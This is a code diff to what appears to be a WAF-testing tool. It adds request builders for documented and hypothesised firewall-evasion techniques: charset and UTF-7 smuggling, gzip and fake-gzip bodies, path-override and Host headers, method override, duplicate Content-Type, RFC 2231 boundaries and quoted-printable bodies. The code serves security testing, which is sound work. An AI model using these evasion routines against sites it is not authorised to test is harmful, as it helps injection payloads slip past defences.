@@ -8,6 +8,10 @@ but not a JSON body, or the body but not a header.
 from __future__ import annotations
 
 import asyncio
+import base64
+import gzip
+import json
+import quopri
 import time
 from dataclasses import dataclass, field
 from typing import Dict, List, Optional
@@ -32,13 +36,34 @@ INJECTION_POINTS = [
     "graphql",     # GraphQL POST, PAYLOAD inside a query argument
     "multipart",   # multipart/form-data field value
     # --- Parser-discrepancy injection points (2026 research) ---
-    "query_hpp",   # HTTP Parameter Pollution: PAYLOAD split across 2 occurrences of `param`
-    "json_dupkey", # JSON body with a duplicate key: decoy value, then PAYLOAD
+    "query_hpp",        # HTTP Parameter Pollution: PAYLOAD split across 2 occurrences of `param`
+    "json_dupkey",      # JSON body with a duplicate key: decoy value, then PAYLOAD
+    "multipart_charset", # multipart part with an exotic charset (CVE-2026-21876)
+    "body_gzip",        # gzip-Content-Encoded JSON body (Content-Encoding confusion)
+    # --- Trust-boundary / path-override bypasses (any reverse-proxy stack) ---
+    "header_x_original_url",   # literal path stays benign; PAYLOAD rides in X-Original-URL
+    "header_x_rewrite_url",    # same idea, X-Rewrite-URL
+    "header_x_forwarded_host", # PAYLOAD as the claimed original Host (vhost/routing confusion)
+    # --- Original synthesis (unverified hypotheses, not disclosed techniques — see
+    # docs/RESEARCH_AND_ROADMAP.md §11) ---
+    "body_gzip_mismatch",     # claims Content-Encoding: gzip but body is plain (not actually gzipped)
+    "header_method_override", # literal GET; X-HTTP-Method-Override/X-Method-Override claims POST
+    # --- WAF Manis / "Break the Wall from Bottom" (IEEE S&P 2024, DOI
+    # 10.1109/SP54263.2024.00129) protocol-level evasion taxonomy ---
+    "header_dup_content_type",        # two conflicting Content-Type headers on one request
+    "content_type_variant",           # non-standard MIME subtype (application/x-a-json) around a JSON body
+    "multipart_boundary_rfc2231",     # RFC 2231 extended-parameter-encoded boundary (boundary*=us-ascii''...)
+    "body_quoted_printable",          # Content-Transfer-Encoding: quoted-printable body
+    "body_charset_utf7_urlencoded",   # charset=utf-7 smuggled x-www-form-urlencoded body
 ]
 
 # Injection points that represent API traffic (used by --api convenience flag).
 API_POINTS = ["body_json", "json_nested", "json_array", "json_key",
-              "xml_body", "soap_body", "graphql", "multipart", "json_dupkey"]
+              "xml_body", "soap_body", "graphql", "multipart", "json_dupkey",
+              "multipart_charset", "body_gzip", "body_gzip_mismatch",
+              "header_dup_content_type", "content_type_variant",
+              "multipart_boundary_rfc2231", "body_quoted_printable",
+              "body_charset_utf7_urlencoded"]
 
 
 @dataclass
@@ -50,6 +75,26 @@ class ResponseRecord:
     reset: bool = False          # connection reset / refused
     error: Optional[str] = None  # transport error description
     headers: Dict[str, str] = field(default_factory=dict)
+
+
+def _force_utf7(s: str, chars: str = "<>\"'&;") -> str:
+    """Shift-encode just the given characters as UTF-7 (RFC 2152), leaving
+    everything else as plain ASCII. Needed because CPython's built-in utf-7
+    codec treats all printable ASCII (including '<'/'>') as "direct" and
+    passes them through unchanged, which would defeat the charset-smuggling
+    technique this exists for: a WAF doing a literal byte-level scan for
+    e.g. "<script" needs those characters actually shift-encoded
+    (+ADw-script+AD4-) to miss it, while a backend that decodes the
+    declared charset=utf-7 reconstitutes the original payload."""
+    out = []
+    for ch in s:
+        if ch in chars:
+            b = ch.encode("utf-16-be")
+            b64 = base64.b64encode(b).decode("ascii").rstrip("=")
+            out.append(f"+{b64}-")
+        else:
+            out.append(ch)
+    return "".join(out)
 
 
 def build_request(
@@ -150,6 +195,162 @@ def build_request(
         esc = payload.replace("\\", "\\\\").replace('"', '\\"').replace("\n", "\\n")
         content = ('{"%s": "ok", "%s": "%s"}' % (param, param, esc)).encode("utf-8")
         headers.setdefault("Content-Type", "application/json")
+    elif point == "multipart_charset":
+        # Multipart charset-confusion (CVE-2026-21876): ModSecurity CRS rule
+        # 922110 checks the charset declared in EACH multipart part's own
+        # Content-Type header, but a capture-variable bug let a part declare
+        # a non-whitelisted charset (e.g. UTF-7) and slip through anyway —
+        # fixed in CRS 4.22.0/3.3.8. Whether patched or not, "does this WAF
+        # validate charset on every part, not just the first" is worth
+        # re-testing on any WAF. Built raw (not via httpx's multipart
+        # helper) so the per-part Content-Type is exactly what's on the wire.
+        method = "POST" if method == "GET" else method
+        boundary = "----waftestBoundaryCharset"
+        body = (
+            f"--{boundary}\r\n"
+            f'Content-Disposition: form-data; name="{param}"\r\n'
+            f"Content-Type: text/plain; charset=utf-7\r\n\r\n"
+            f"{payload}\r\n"
+            f"--{boundary}--\r\n"
+        ).encode("utf-8", errors="backslashreplace")
+        content = body
+        headers["Content-Type"] = f"multipart/form-data; boundary={boundary}"
+    elif point == "body_gzip":
+        # Content-Encoding confusion (Bishop Fox's Imperva Cloud WAF
+        # finding): a WAF that inspects the request body as received,
+        # without transparently decompressing a gzip-Content-Encoded body,
+        # never sees the plaintext payload — while any backend/CDN that
+        # DOES decompress Content-Encoding transparently (the norm) receives
+        # it in full. Most WAFs handle this correctly today; worth
+        # re-verifying on any specific deployment regardless.
+        method = "POST" if method == "GET" else method
+        content = gzip.compress(json.dumps({param: payload}).encode("utf-8"))
+        headers["Content-Encoding"] = "gzip"
+        headers.setdefault("Content-Type", "application/json")
+    elif point in ("header_x_original_url", "header_x_rewrite_url"):
+        # Path-override bypass (Orange Tsai's path-normalization/parser-
+        # confusion lineage; PortSwigger's documented X-Original-URL /
+        # X-Rewrite-URL technique): many frameworks and reverse-proxy
+        # middlewares honor one of these headers to internally re-route the
+        # request, but a front-end WAF that only inspects the literal
+        # request-line path never sees the real target. The visible path
+        # stays benign ("/"); the payload (as a path) travels in the header.
+        header_name = "X-Original-URL" if point == "header_x_original_url" else "X-Rewrite-URL"
+        headers[header_name] = "/" + payload.lstrip("/")
+    elif point == "header_x_forwarded_host":
+        # Host-header / virtual-host confusion (OWASP WSTG, PortSwigger):
+        # some stacks route or apply security decisions based on a claimed
+        # "original" Host from X-Forwarded-Host rather than re-validating
+        # it, while a WAF's Host-based rule only ever looks at the real
+        # Host header (unchanged here).
+        headers["X-Forwarded-Host"] = payload
+    elif point == "body_gzip_mismatch":
+        # ORIGINAL SYNTHESIS — unverified hypothesis, not a disclosed
+        # technique (see docs/RESEARCH_AND_ROADMAP.md §11). Extends the
+        # documented Imperva real-gzip bypass (§9.8/`body_gzip`): here the
+        # header LIES. We declare Content-Encoding: gzip but send plain,
+        # un-compressed bytes. If a WAF tries to gzip-decompress before
+        # inspecting and treats a decompression failure as fail-open (pass
+        # the body through un-inspected rather than blocking it outright),
+        # that creates the same blind spot as the real-gzip case without
+        # the WAF needing to mis-handle anything actually valid.
+        method = "POST" if method == "GET" else method
+        content = json.dumps({param: payload}).encode("utf-8")  # deliberately NOT gzipped
+        headers["Content-Encoding"] = "gzip"
+        headers.setdefault("Content-Type", "application/json")
+    elif point == "header_method_override":
+        # ORIGINAL SYNTHESIS — unverified hypothesis, not a disclosed
+        # technique. Many WAF rule sets apply body-inspection rules mainly
+        # to methods conventionally expected to carry state-changing
+        # payloads (POST/PUT/PATCH/DELETE), skipping or lightly inspecting
+        # GET bodies as a performance assumption — while widely-deployed
+        # method-override middleware (common in Rails/Node/API-gateway
+        # stacks: X-HTTP-Method-Override, X-Method-Override, or a `_method`
+        # form field) lets the backend treat a literal GET as a POST.
+        # Hypothesis: send the request as a literal GET (light/no body
+        # inspection) while the override header makes the backend process
+        # it as a state-changing POST.
+        headers["X-HTTP-Method-Override"] = "POST"
+        headers["X-Method-Override"] = "POST"
+        method = "GET"
+        content = json.dumps({param: payload}).encode("utf-8")
+        headers.setdefault("Content-Type", "application/json")
+    elif point == "header_dup_content_type":
+        # WAF Manis / "Break the Wall from Bottom" (IEEE S&P 2024, Wang et
+        # al., DOI 10.1109/SP54263.2024.00129) — "Parameter Type Confusion"
+        # root cause, "Multiple Content-Type Headers" example. Two
+        # conflicting Content-Type headers on one request: a WAF that reads
+        # only one of them (first or last) may select a different body
+        # parser than the backend framework does, inspecting a different
+        # view of the body than what's actually processed.
+        method = "POST" if method == "GET" else method
+        content = json.dumps({param: payload}).encode("utf-8")
+        headers.pop("Content-Type", None)
+        header_items = list(headers.items()) + [
+            ("Content-Type", "text/plain"),
+            ("Content-Type", "application/json"),
+        ]
+        headers = header_items  # list of tuples: lets a literal duplicate through
+    elif point == "content_type_variant":
+        # WAF Manis "Parameter Type Confusion" root cause, "Content-Type
+        # Variant" example: a non-standard MIME subtype around an otherwise
+        # normal JSON body. A WAF that content-type-sniffs strictly on
+        # "application/json" may fall back to no/weaker body inspection,
+        # while many backend frameworks parse the body as JSON regardless
+        # of the exact subtype string.
+        method = "POST" if method == "GET" else method
+        content = json.dumps({param: payload}).encode("utf-8")
+        headers["Content-Type"] = "application/x-a-json"
+    elif point == "multipart_boundary_rfc2231":
+        # WAF Manis "RFC Support Gap" root cause, "RFC 2231 Support"
+        # example: the paper reports this bypassed Huawei Cloud WAF. The
+        # multipart boundary parameter is declared using RFC 2231 extended
+        # parameter encoding (boundary*=charset'lang'value) instead of the
+        # plain boundary=value form. A WAF parser that only recognizes the
+        # plain form fails to locate the real boundary (and so never finds
+        # the parts to inspect), while a backend multipart parser that
+        # implements RFC 2231 decodes it correctly.
+        method = "POST" if method == "GET" else method
+        boundary = "waftestRFC2231Boundary"
+        content = (
+            f"--{boundary}\r\n"
+            f'Content-Disposition: form-data; name="{param}"\r\n\r\n'
+            f"{payload}\r\n"
+            f"--{boundary}--\r\n"
+        ).encode("utf-8", errors="backslashreplace")
+        headers["Content-Type"] = f"multipart/form-data; boundary*=us-ascii''{boundary}"
+    elif point == "body_quoted_printable":
+        # WAF Manis "RFC Support Gap" root cause, "Deprecated
+        # Content-Transfer-Encoding Header" example: the paper reports this
+        # bypassed Google Cloud Armor, Fortinet, and Azure. The body is
+        # encoded as quoted-printable (a transfer encoding meant for email
+        # MIME, now rarely used over HTTP) with the matching header set. A
+        # WAF that inspects the raw (still-encoded) bytes never sees the
+        # decoded payload, while a backend that honors the declared
+        # Content-Transfer-Encoding decodes it before use. Note: quoted-
+        # printable only escapes '=' itself and non-ASCII/control bytes —
+        # it leaves plain ASCII (including "<script>") untouched, so its
+        # practical payload-hiding value is for substrings containing '='
+        # (e.g. SQLi's "1=1"), not arbitrary tag-based payloads.
+        method = "POST" if method == "GET" else method
+        raw = json.dumps({param: payload}).encode("utf-8")
+        content = quopri.encodestring(raw)
+        headers["Content-Transfer-Encoding"] = "quoted-printable"
+        headers.setdefault("Content-Type", "application/json")
+    elif point == "body_charset_utf7_urlencoded":
+        # WAF Manis "RFC Support Gap" root cause, "Charset Support" example:
+        # the paper reports this bypassed Microsoft Azure WAF against a
+        # Django backend. Unlike `multipart_charset` (a multipart part
+        # declaring charset=utf-7), this is a plain
+        # application/x-www-form-urlencoded body with charset=utf-7
+        # declared, and the dangerous characters shift-encoded per RFC 2152
+        # (see _force_utf7) so a WAF's literal byte scan for e.g.
+        # "<script" never matches, while a backend that decodes the
+        # declared charset reconstitutes the original payload.
+        method = "POST" if method == "GET" else method
+        smuggled = _force_utf7(payload)
+        content = f"{param}={smuggled}".encode("ascii", errors="replace")
+        headers["Content-Type"] = "application/x-www-form-urlencoded; charset=utf-7"
     else:
         raise ValueError(f"unknown injection point: {point!r}")
 
